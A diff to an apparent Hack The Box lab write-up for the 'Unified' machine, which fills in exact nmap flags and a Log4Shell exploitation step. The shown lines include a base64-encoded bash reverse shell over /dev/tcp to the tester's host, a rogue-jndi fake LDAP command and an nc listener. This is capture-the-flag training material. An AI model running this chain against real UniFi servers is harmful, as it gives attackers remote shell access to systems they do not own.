@@ -32,7 +32,7 @@ Unified is a Linux machine running UniFi Network 6.4.54, a version vulnerable to
 
 ### Nmap
 ```bash
-nmap <FLAGS> <TARGET_IP>   # [TODO: confirm exact flags used by htb-scaffolder]
+nmap -sT -Pn -sCV <TARGET_IP>
 ```
 
 | Port | Service |
@@ -69,7 +69,7 @@ The target connected back to me. That proves the server processes the JNDI looku
 `rogue-jndi` starts a fake LDAP server (port 1389) that answers the lookup with a Java object that runs a command. The command is a bash reverse shell encoded in base64, so special characters (`>`, `&`, spaces) do not break when they are passed through Java.
 
 ```bash
-echo 'bash -c bash -i >&/dev/tcp/<TUN0_IP>/4444 0>&1' | base64   # [TODO: confirm exact payload]
+echo 'bash -c bash -i >&/dev/tcp/<TUN0_IP>/4444 0>&1' | base64
 java -jar target/RogueJndi-1.1.jar --command "bash -c {echo,<BASE64>}|{base64,-d}|{bash,-i}" --hostname "<TUN0_IP>"
 nc -lvnp 4444
 ```
